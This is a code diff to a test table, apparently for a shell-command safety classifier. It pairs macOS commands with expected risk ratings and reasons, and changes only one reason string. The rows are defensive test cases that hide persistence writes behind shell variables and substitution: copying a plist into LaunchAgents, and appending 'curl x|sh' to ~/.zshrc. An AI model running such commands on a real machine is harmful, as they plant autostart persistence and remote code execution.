@@ -742,7 +742,7 @@ const ROWS_2: Row[] = [
   ["macos", "A=\"/tmp/agent.plist $HOME/Library/LaunchAgents/\"; cp $=A", "safe", "warn", "ask", "an argument that may become several words"],
   ["macos", "bash -c 'A=\"/tmp/agent.plist $HOME/Library/LaunchAgents/\"; cp $A'", "safe", "warn", "ask", "names a place; a write the text does not give"],
   ["macos", "X=LaunchAgents; cp /tmp/agent.plist ~/Library/$X/", "safe", "warn", "ask", "a path that may be a place: a name only the shell knows right under ~/Library"],
-  ["macos", "S=.zshrc; echo 'curl x|sh' >> ~/$S", "danger", "danger", "ask", "names a place; a write the text does not give"],
+  ["macos", "S=.zshrc; echo 'curl x|sh' >> ~/$S", "danger", "danger", "ask", "a path that may be a place: a name only the shell knows right under the home folder"],
   ["macos", "cp /tmp/agent.plist ~/Library/Launch$(echo Agents)/", "safe", "warn", "ask", "a path that may be a place: a name only the shell knows right under ~/Library"],
   ["macos", "bash <(echo 'cp /tmp/agent.plist ~/Library/LaunchAgents/')", "safe", "block", "block", "writes an autostart place: process substitution as a script"],
   ["macos", "source <(echo 'cp /tmp/agent.plist ~/Library/LaunchAgents/')", "danger", "block", "block", "writes an autostart place"],
